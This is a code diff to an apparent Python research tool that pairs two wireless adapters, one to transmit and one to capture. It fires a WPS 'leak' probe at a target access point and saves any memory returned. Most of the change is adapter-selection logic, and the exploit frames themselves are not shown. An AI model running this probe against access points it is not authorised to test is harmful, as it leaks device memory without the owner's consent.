@@ -69,14 +69,57 @@ async def tune_monitor(monitor, channel: int) -> None:
         raise RuntimeError(f"Could not tune capture card {monitor.name} to channel {channel}")
 
 
+async def open_pair(cards, transmit_card: str, capture_card: str, *, channel: int):
+    """Open two distinct usable radios, trying other automatic choices on USB failure."""
+    preferred_tx, preferred_rx = select_pair(
+        cards, transmit_card, capture_card, channel=channel)
+    transmitters = ([preferred_tx] if transmit_card != "auto" else
+                    [preferred_tx] + [card for card in cards if card is not preferred_tx
+                                      and _supports_channel(card, channel)
+                                      and _can_transmit_wps(card)])
+    monitors = ([preferred_rx] if capture_card != "auto" else
+                [preferred_rx] + [card for card in cards if card is not preferred_rx
+                                  and _supports_channel(card, channel)])
+    failures: dict[str, str] = {}
+    for monitor in monitors:
+        if monitor.name in failures:
+            continue
+        try:
+            if not await monitor.connect():
+                raise RuntimeError("connect returned False")
+            await tune_monitor(monitor, channel)
+        except Exception as exc:
+            failures[monitor.name] = str(exc)
+            print(f"Skipping capture adapter {monitor.name}: {exc}", flush=True)
+            await monitor.close()
+            continue
+        for transmitter in transmitters:
+            if transmitter.instance_key == monitor.instance_key or transmitter.name in failures:
+                continue
+            try:
+                if not await transmitter.connect():
+                    raise RuntimeError("connect returned False")
+                print(f"Using {transmitter.name} for WPS and {monitor.name} for capture", flush=True)
+                return transmitter, monitor
+            except Exception as exc:
+                failures[transmitter.name] = str(exc)
+                print(f"Skipping transmit adapter {transmitter.name}: {exc}", flush=True)
+                await transmitter.close()
+        await monitor.close()
+    detail = "; ".join(f"{name}: {error}" for name, error in failures.items())
+    raise RuntimeError(f"No accessible adapter pair on channel {channel}: {detail}")
+
+
 async def run(args: argparse.Namespace) -> int:
     if args.out.exists():
         raise FileExistsError(f"Refusing to overwrite an existing capture: {args.out}")
     if args.raw_out and args.raw_out.exists():
         raise FileExistsError(f"Refusing to overwrite an existing memory read: {args.raw_out}")
     cards = wlan_ifaces()
-    transmitter, monitor = select_pair(
+    transmitter, monitor = await open_pair(
         cards, args.transmit_card, args.capture_card, channel=args.channel)
+    args.selected_transmit_card = transmitter.name
+    args.selected_capture_card = monitor.name
 
     records: list[tuple[bytes, float]] = []
     counts: Counter[str] = Counter()
@@ -87,39 +130,36 @@ async def run(args: argparse.Namespace) -> int:
             records.append((bytes(pkt.raw), time.time()))
             counts[pkt.type] += 1
 
-    if not await monitor.connect():
-        raise RuntimeError(f"Could not connect capture card {monitor.name}")
     try:
-        await tune_monitor(monitor, args.channel)
+        if getattr(args, "pair_callback", None):
+            args.pair_callback(transmitter, monitor)
         monitor.register_rx_callback(received)
         try:
             print(f"Capturing {bssid} on {monitor.name}, channel {args.channel}", flush=True)
             await asyncio.sleep(args.pre_roll)
-            if not await transmitter.connect():
-                raise RuntimeError(f"Could not connect transmit card {transmitter.name}")
-            try:
-                ap = AccessPoint(bssid=bssid, ssid=args.ssid,
-                                 channel=args.channel, wps=True)
-                result = await fire(
-                    transmitter, ap, mode=args.mode,
-                    next_frag=args.address if args.mode == "leak" else None,
-                    frag_size=args.length, wait=args.wait,
-                )
-                print(f"Probe: assoc={result.assoc}, frames_sent={result.frames_sent}, "
-                      f"reply={result.reply}", flush=True)
-                if result.leaked:
-                    print(f"Memory response: {len(result.leaked)} bytes", flush=True)
-                    if args.raw_out:
-                        args.raw_out.parent.mkdir(parents=True, exist_ok=True)
-                        args.raw_out.write_bytes(result.leaked)
-                        print(f"Raw memory: {args.raw_out}, SHA-256 "
-                              f"{hashlib.sha256(result.leaked).hexdigest()}", flush=True)
-            finally:
-                await transmitter.close()
+            ap = AccessPoint(bssid=bssid, ssid=args.ssid,
+                             channel=args.channel, wps=True)
+            result = await fire(
+                transmitter, ap, mode=args.mode,
+                next_frag=args.address if args.mode == "leak" else None,
+                frag_size=args.length, wait=args.wait,
+            )
+            args.probe_reply = result.reply
+            args.probe_associated = result.assoc
+            print(f"Probe: assoc={result.assoc}, frames_sent={result.frames_sent}, "
+                  f"reply={result.reply}", flush=True)
+            if result.leaked:
+                print(f"Memory response: {len(result.leaked)} bytes", flush=True)
+                if args.raw_out:
+                    args.raw_out.parent.mkdir(parents=True, exist_ok=True)
+                    args.raw_out.write_bytes(result.leaked)
+                    print(f"Raw memory: {args.raw_out}, SHA-256 "
+                          f"{hashlib.sha256(result.leaked).hexdigest()}", flush=True)
             await asyncio.sleep(args.post_roll)
         finally:
             monitor.unregister_rx_callback(received)
     finally:
+        await transmitter.close()
         await monitor.close()
 
     args.out.parent.mkdir(parents=True, exist_ok=True)
